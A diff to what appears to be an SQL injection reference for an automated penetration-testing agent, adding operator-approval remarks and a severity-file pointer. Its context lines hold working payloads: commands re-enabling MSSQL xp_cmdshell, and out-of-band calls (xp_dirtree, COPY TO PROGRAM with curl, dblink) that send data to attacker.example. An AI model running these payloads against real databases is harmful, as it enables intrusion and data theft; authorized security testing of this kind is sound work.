@@ -26,9 +26,9 @@ payload. File writes and OS commands change target state and need operator appro
 | MSSQL | `xp_cmdshell` | Off by default; re-enabling needs sysadmin: `EXEC sp_configure 'show advanced options',1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE;`. Absent on Azure SQL Database. |
 | Managed (RDS, Aurora, Cloud SQL, Azure SQL) | any file/OS step | FILE is never granted and OS access is blocked: go for data extraction → credentials in application tables instead. |
 
-Cross-database reach is the usual Critical path: `information_schema.schemata` (MySQL) or
+Cross-database reach is the impact to size: `information_schema.schemata` (MySQL) or
 `master..sysdatabases` (MSSQL) lists co-hosted databases, and a shared multi-tenant database means
-one injection reaches every tenant.
+one injection reaches every tenant (severity: `agent/references/finding-fp-and-severity-gate.md`).
 
 ## WAF Bypass Techniques
 
@@ -87,7 +87,9 @@ See `nosql-injection-payloads.md` for MongoDB operator injection, blind extracti
 '; EXEC master..xp_dirtree '\\attacker.example\share'--
 '; EXEC master..xp_fileexist '\\attacker.example\share'--
 
--- PostgreSQL (COPY / dblink)
+-- PostgreSQL (dblink / COPY)
+-- COPY … TO PROGRAM runs an OS command on the database host: exploit approval first (gate table
+-- above); prefer dblink or DNS for detection.
 '; COPY (SELECT version()) TO PROGRAM 'curl http://attacker.example/?v='||version()--
 -- Requires dblink extension:
 '; SELECT dblink_send_query('host=attacker.example dbname=x','SELECT version()')--
